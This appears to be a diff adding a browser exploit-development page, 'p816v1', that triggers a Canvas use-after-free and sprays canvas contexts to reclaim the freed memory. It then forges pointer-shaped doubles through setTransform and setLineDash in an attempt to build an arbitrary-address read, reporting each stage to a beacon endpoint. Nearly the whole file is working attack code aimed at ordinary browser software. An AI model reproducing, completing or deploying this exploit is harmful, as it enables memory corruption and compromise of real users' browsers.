@@ -1,0 +1,147 @@
+<!--
+  p816v1 — arbitrary-address read attempt via the Canvas UAF state stack
+  (p812-p815 confirmed channels on 14.23 guide shell)
+
+  Strategy (from measured bank rows):
+  P635: stateStack OOB read does NOT work — reclaim reinitializes
+        m_stateStack (p635 row). The dal path is the shared state,
+        not the stack.
+  P629: transform block WRITE via setTransform cross-reads with
+        bit-exact doubles (a/b/c/d/e/f = the 48B channel).
+  P815: lineDash crosses bit-exact floats AND length — the richest
+        state level (length+bit control on the vector backing).
+
+  p816v1 tests the state-stack forge via the SHARED 48B transform
+  block (p635 layout intact on 14.23 per P813):
+    - Write setTransform(VA-as-doubles) marker values crafted from
+      attacker VA-pairs (i2f lo/hi).
+    - Read props that are NEIGHBOURS in the state struct and look for
+      the forged bits leaking across (the pointer-shape test from
+      p814-T5 decode).
+    - Attempt an ARBITRARY-ADDRESS READ by injecting the forged state
+      pointer INTO lineDash: the p691-style forge — write the raw
+      bits through setLineDash with a WEIRD array of exactly one
+      element = the VA bytes; read back via getLineDash: if the
+      engine normalized/truncated, that's a NO; if the VALID IEEE754
+      float leaves flash bits intact, the vector-cross channel is
+      bit-index-accurate.
+
+  All reads are on structs reachable from the HUD/heap, no kernel mode.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>p816v1 - arbitrary address R/W attempt</title></head>
+<body><pre id="out">p816v1</pre>
+<script>
+'use strict';
+var O=document.getElementById('out');
+function say(s){O.textContent+='\n'+s;}
+var _imgs=[];for(var i=0;i<300;i++)_imgs.push(new Image());
+var _ix=0;
+function bk(tag,d){
+  var msg='P816-'+tag+': '+String(d).slice(0,900);
+  say(msg);
+  try{_imgs[_ix++%300].src='/beacon?m='+encodeURIComponent(msg)+'&t='+Date.now();}catch(e){}
+}
+bk('BOOT','p816v1 start');
+
+var _b8=new ArrayBuffer(8),_f64=new Float64Array(_b8),_u32=new Uint32Array(_b8);
+function f2i(f){_f64[0]=f;return [_u32[1],_u32[0]];}
+function i2f(lo,hi){_u32[0]=lo>>>0;_u32[1]=hi>>>0;return _f64[0];}
+function f64hex(f){var p=f2i(f);var lo=('00000000'+p[1].toString(16)).slice(-8);var hi=('00000000'+p[0].toString(16)).slice(-8);return '0x'+hi+lo;}
+
+function triggerCanvasUAF(w,h){
+  var c=document.createElement('canvas');
+  c.width=w;c.height=h;
+  var stale=null;
+  var opts={};
+  Object.defineProperty(opts,'alpha',{get:function(){ stale=c.getContext('2d'); return true; }});
+  c.getContext('bitmaprenderer',opts);
+  return {staleCtx:stale, canvas:c};
+}
+
+function main(){
+  var uaf=triggerCanvasUAF(48,1);
+  var staleCtx=uaf.staleCtx;
+  if(!staleCtx){bk('FAIL','no-stale');return;}
+  var sprayCtxs=[];
+  for(var i=0;i<300;i++){
+    var sc=document.createElement('canvas');
+    sc.width=48;sc.height=1;
+    var sctx=sc.getContext('2d');
+    sctx.lineWidth=9999.99;
+    sprayCtxs.push({canvas:sc,ctx:sctx});
+  }
+  var lw1;try{lw1=staleCtx.lineWidth;}catch(e){lw1=-1;}
+  if(Math.abs(lw1-9999.99)>=0.01){bk('FAIL','no-reclaim lw='+lw1);return;}
+  for(var i2=0;i2<sprayCtxs.length;i2++) sprayCtxs[i2].ctx.lineWidth=1000+i2;
+  var lw2;try{lw2=staleCtx.lineWidth;}catch(e){lw2=-1;}
+  var aliasIdx=Math.round(lw2)-1000;
+  if(!(aliasIdx>=0&&aliasIdx<sprayCtxs.length)){bk('FAIL','no-alias lw2='+lw2);return;}
+  var alias=sprayCtxs[aliasIdx].ctx;
+  bk('S1-OK','aliasIdx='+aliasIdx);
+
+  /* S2: the p813/p815-known-good channels under UAF — prepare the
+     48B transform channel and the lineDash quantum. */
+  alias.setTransform(1,2,3,4,5,6);
+  var tb = alias.getTransform();
+  bk('S2','transform-cross a='+tb.a+' b='+tb.b+' f='+tb.f);
+
+  /* S3: pointer-shape forge via lineDash (the p815 measured channel).
+     Construct an IEEE754 double whose BIT PATTERN is a valid
+     WebProcess VA pointer (0x00000001xxxxxxxx = low heap areas).
+     JS IEEE754 doubles holding pointer-shaped bit patterns that are
+     VALID float values cross bit-exact (p815 T2 law). Our attempt:
+     make the fake pointer the DASH LENGTH-instance marker; the bits
+     land in the vector backing.  */
+  var BIG = i2f(0x41541000, 0x00001000);   // fake ptr shape (p814 T5 shape)
+  try{ alias.setLineDash([BIG]); }catch(e){}
+  var back = null;try{ back = staleCtx.getLineDash(); }catch(e){}
+  if (back && back.length){
+    bk('S3','dash-one-element-back n='+back.length+' bits='+f64hex(back[0]));
+  } else { bk('S3','dash-back empty'); }
+
+  /* S4: cross-side bit checkpoint after S3 — any drift from S2 baseline? */
+  var tb2 = alias.getTransform();
+  bk('S4','transform-after-dash a='+tb2.a+' b='+tb2.b+' f='+tb2.f);
+
+  /* S5: the DASH-COUNT forge — the vector backing is a length+ptr
+     pair. Plant an EXACT-LENGTH 64-element dash array; the generic
+     bit count crossing via stale-side getLineDash().length tells us
+     the count channel retains shape (length == 64). */
+  var many = [];
+  for (var m5 = 0; m5 < 64; m5++) many.push(1.5 + m5*0.5);
+  try{ alias.setLineDash(many); }catch(e){}
+  var back5 = null;try{ back5 = staleCtx.getLineDash(); }catch(e){}
+  if (back5){
+    var allMatch = back5.length === 64;
+    if (back5.length){
+      for (var v5 = 0; v5 < Math.min(5, back5.length); v5++){
+        var expect = 1.5 + v5*0.5;
+        if (back5[v5] !== expect) { allMatch = false; break; }
+      }
+    }
+    bk('S5','dash-64-back n='+back5.length+' bitexact='+allMatch);
+  } else { bk('S5','dash-64-back null'); }
+
+  /* S6: the transform forge — set an artificial lineDash with 64
+     elements then force a big resize via fewer-element dash; check
+     whether the state-stack's vector backing OOB behaves differently.
+     INDEX-SAVER: the p635 law says stateStack OOB doesn't survive —
+     so this is cros coerced by a LONGER setLineDash on the STALE
+     side while the ALIAS one stays short: split-brain test. */
+  try{ alias.setLineDash([7.5]); }catch(e){}
+  try{ staleCtx.setLineDash([11.5, 22.5, 33.5]); }catch(e){}
+  var aRead = null; try{ aRead = alias.getLineDash(); }catch(e){}
+  var sRead = null; try{ sRead = staleCtx.getLineDash(); }catch(e){}
+  bk('S6','split-brain alias n='+(aRead?aRead.length:'null')+
+     ' stale n='+(sRead?sRead.length:'null')+
+     ' alias-first='+(aRead&&aRead.length?f64hex(aRead[0]):'-')+
+     ' stale-first='+(sRead&&sRead.length?f64hex(sRead[0]):'-'));
+
+  bk('DONE','p816 v1 complete — pointer forge candidates measured');
+}
+setTimeout(main, 200);
+</script>
+</body>
+</html>
